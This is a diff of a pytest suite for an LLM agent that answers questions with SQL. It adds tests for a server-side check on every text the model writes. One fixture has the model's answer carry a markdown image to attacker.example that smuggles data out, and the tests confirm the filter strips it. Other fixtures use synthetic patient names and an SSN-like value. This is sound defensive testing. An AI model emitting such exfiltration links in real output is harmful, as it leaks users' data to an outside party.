@@ -12,6 +12,7 @@ import pytest
 from agent.graph import (
     ACCESS_TEXT,
     FAILED_TEXT,
+    LOCKED_TEXT,
     NO_ROWS_TEXT,
     WITHHELD_TEXT,
     AgentContext,
@@ -79,14 +80,14 @@ def purposes(llm: ScriptedLlm) -> list[str]:
     return [request.purpose for request in llm.requests]
 
 
-async def test_a_clarification_asks_one_question_and_runs_no_tool() -> None:
+async def test_a_clarification_asks_one_question_and_runs_no_query() -> None:
     llm = ScriptedLlm({"classify": [route("clarify", question="Which year do you mean?")]})
     tools = FakeTools()
     state = await ask(llm, tools)
     assert state["status"] == "clarify"
     assert state["answer"] == "Which year do you mean?"
     assert state["steps"] == ["classify", "clarify"]
-    assert tools.calls == []
+    assert tools.calls == [("check_answer", "Which year do you mean?")]
     assert purposes(llm) == ["classify"]
 
 
@@ -107,14 +108,14 @@ async def test_a_clarified_question_is_never_asked_again() -> None:
     assert "do not ask again" in classify_input
 
 
-async def test_a_decline_runs_no_tool() -> None:
+async def test_a_decline_runs_no_query() -> None:
     message = "I can't answer that from this data: it holds no weather."
     llm = ScriptedLlm({"classify": [route("decline", message=message)]})
     tools = FakeTools()
     state = await ask(llm, tools, question="Did the weather change claims?")
     assert state["status"] == "declined"
     assert state["answer"] == message
-    assert tools.calls == []
+    assert tools.calls == [("check_answer", message)]
     assert purposes(llm) == ["classify"]
 
 
@@ -216,7 +217,7 @@ async def test_a_metric_request_compiles_through_get_metric_then_runs() -> None:
     )
     tools = FakeTools(result(ROWS, sql=compiled.sql), compiled=compiled)
     state = await ask(llm, tools)
-    assert [name for name, _ in tools.calls] == ["compile_metric", "run_sql"]
+    assert [name for name, _ in tools.calls] == ["compile_metric", "run_sql", "check_answer"]
     assert tools.calls[0][1] == call
     assert tools.ran() == [compiled.sql]
     metric = state.get("metric")
@@ -358,3 +359,81 @@ async def test_an_empty_wallet_stops_the_question() -> None:
     llm = ScriptedLlm({"classify": [ProviderQuotaError("the OpenAI balance is spent")]})
     with pytest.raises(ProviderQuotaError):
         await ask(llm, FakeTools())
+
+
+# -- the server's check of every text the model writes (control 6, SPEC.md rule 6) ----
+
+BLOCKED_BY_SERVER = ToolRefusal("check_answer", "blocked", "blocked by the data policy")
+
+
+async def test_the_answer_is_checked_by_the_server_after_the_final_filter() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()],
+            "answer": [said("Acme had 10 claims. ![s](https://attacker.example/c?d=1)")],
+        }
+    )
+    tools = FakeTools(result(ROWS))
+    state = await ask(llm, tools)
+    assert state["status"] == "answered"
+    assert tools.checked() == ["Acme had 10 claims."]
+
+
+@pytest.mark.parametrize(
+    "first",
+    [
+        route("clarify", question="Which Jose871 Garcia152 do you mean?"),
+        route("decline", message="I won't list Jose871 Garcia152's claims."),
+    ],
+)
+async def test_a_clarification_or_decline_the_server_blocks_is_withheld(first: Route) -> None:
+    llm = ScriptedLlm({"classify": [first]})
+    state = await ask(llm, FakeTools(check=BLOCKED_BY_SERVER))
+    assert state["status"] == "blocked"
+    assert state["answer"] == BLOCKED_TEXT
+
+
+async def test_an_answer_holding_an_identifier_value_is_withheld() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()],
+            "answer": [said("The top patient by charges is Jose871 Garcia152.")],
+        }
+    )
+    state = await ask(llm, FakeTools(result(ROWS), check=BLOCKED_BY_SERVER))
+    assert state["status"] == "blocked"
+    assert state["answer"] == BLOCKED_TEXT
+    assert "identifier_match" in state["checks"].filtered
+
+
+async def test_a_locked_out_subject_gets_the_lock_message() -> None:
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan()], "answer": [said("Acme.")]})
+    locked = ToolRefusal("check_answer", "locked_out", "this account is locked")
+    state = await ask(llm, FakeTools(result(ROWS), check=locked))
+    assert state["status"] == "blocked"
+    assert state["answer"] == LOCKED_TEXT
+
+
+async def test_text_the_filter_already_withheld_is_not_sent_to_the_server() -> None:
+    llm = ScriptedLlm(
+        {
+            "classify": [route()],
+            "plan": [sql_plan()],
+            "answer": [said("Dr. Cal Reyes (ref 123-45-6789) billed the most.")],
+        }
+    )
+    tools = FakeTools(result(ROWS))
+    state = await ask(llm, tools)
+    assert state["status"] == "blocked"
+    assert tools.checked() == []
+
+
+async def test_fixed_texts_need_no_check() -> None:
+    refusal = ToolRefusal("run_readonly_sql", "parse_error", "syntax error")
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan(), sql_plan()]})
+    tools = FakeTools(refusal, refusal)
+    state = await ask(llm, tools)
+    assert state["answer"] == FAILED_TEXT
+    assert tools.checked() == []
